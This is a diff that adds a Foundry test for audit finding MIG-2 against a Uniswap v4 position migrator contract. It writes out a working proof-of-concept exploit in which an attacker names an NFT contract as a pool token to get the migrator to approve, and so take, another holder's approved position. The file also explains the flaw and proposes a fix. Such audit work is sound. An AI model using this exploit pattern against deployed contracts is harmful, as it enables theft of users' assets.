@@ -1,0 +1,68 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity 0.8.38;
+
+import {PoolKey} from "@uniswap/v4-core/src/types/PoolKey.sol";
+import {PoolIdLibrary, PoolId} from "@uniswap/v4-core/src/types/PoolId.sol";
+import {Currency} from "@uniswap/v4-core/src/types/Currency.sol";
+import {IHooks} from "@uniswap/v4-core/src/interfaces/IHooks.sol";
+import {MockERC20} from "solmate/src/test/utils/mocks/MockERC20.sol";
+import {
+    StrangerMigrateGapsBase,
+    StrangerMigrateGapsPM,
+    StrangerMigrateGapsNft,
+    StrangerMigrateGapsFakePoolHook
+} from "./utils/StrangerMigrateGaps.sol";
+import {Access0x1Migrate} from "src/Access0x1Migrate.sol";
+import {Access0x1V4Hook} from "src/Access0x1V4Hook.sol";
+import {IV3PositionManager} from "src/interfaces/IV3PositionManager.sol";
+
+// FINDING MIG-2 (Low, S5). Not compiled (.txt). To run: copy to test/, rename to .t.sol, forge test.
+// This test FAILS on the tree at 22bdd3d. The migrator calls `approve(p.hook, amount)` on `Currency.unwrap(p.key.currency0)`
+// and `.currency1`: addresses and amounts the caller chooses (the amount is whatever the position manager passed to
+// `migrate` says `collect` paid). Name an NFT contract as a "token" and claim a holder's token id as the amount, and
+// that is ERC-721 `approve(hook, tokenId)` made by the migrator, which is an operator of every holder who approved it
+// for all their positions (the documented two-step way). The hook then takes the NFT inside its `deposit`.
+// What stops it on a standard NFT is only the reset after the deposit, `approve(hook, 0)`, which reverts because id 0
+// does not exist (test_stranger_S5_aKeyNamingTheNftContractAsATokenCannotTakeAnApprovedPosition; remove the reset and
+// it fails). If the NFT contract has an id 0 that the migrator may approve (here the stranger owns id 0 and approves
+// the migrator for all of its ids), the reset succeeds and the theft stands.
+// I believe the v3-style managers and the v4 PositionManager mint ids from 1, so this is not reachable on them; I did
+// not read each deployment's source. A fix: never call `approve` on an address the plan names without checking that it
+// is the pool's token as the hook sees it, or read the allowance back instead of resetting by a call that can be
+// satisfied with a number the caller picks.
+
+contract StrangerMigrateGapsFindingTwo is StrangerMigrateGapsBase {
+    using PoolIdLibrary for PoolKey;
+
+    uint256 internal constant VICTIM_ID = 7;
+
+    function setUp() public {
+        _gapsSetUp();
+    }
+
+    function test_finding_aCollectionWithATokenZeroLetsAStrangerTakeAnApprovedPosition() public {
+        StrangerMigrateGapsNft nft = new StrangerMigrateGapsNft();
+        MockERC20 tokA = new MockERC20("A", "A", 18);
+        nft.mint(alice, VICTIM_ID);
+        nft.mint(mallory, 0); // the stranger holds id 0 and lets the migrator approve for it
+        vm.prank(mallory);
+        nft.setApprovalForAll(address(migrate), true);
+        vm.prank(alice);
+        nft.setApprovalForAll(address(migrate), true); // Alice's ordinary preparation for the two-step way
+
+        PoolKey memory k = PoolKey(Currency.wrap(address(tokA)), Currency.wrap(address(nft)), FEE, TICK_SPACING, IHooks(address(0)));
+        StrangerMigrateGapsFakePoolHook fake = new StrangerMigrateGapsFakePoolHook(
+            address(hook), PoolId.unwrap(k.toId()), PoolId.unwrap(key.toId()), int24(6000), int24(12000), uint160(1 << 96)
+        );
+        fake.aim(nft, alice, VICTIM_ID, thief);
+        StrangerMigrateGapsPM hp = new StrangerMigrateGapsPM(IV3PositionManager(address(pm)));
+        hp.setOwner(mallory);
+        tokA.mint(address(hp), 1e18);
+        hp.setPay(address(tokA), address(nft), 1e18, 0, 1e18, VICTIM_ID);
+        Access0x1Migrate.Plan memory p =
+            Access0x1Migrate.Plan(Access0x1V4Hook(payable(address(fake))), k, 0, block.timestamp + 1 hours, mallory);
+        vm.prank(mallory);
+        migrate.migrate(IV3PositionManager(address(hp)), 1, p);
+        assertEq(nft.ownerOf(VICTIM_ID), alice, "Alice's NFT was taken");
+    }
+}
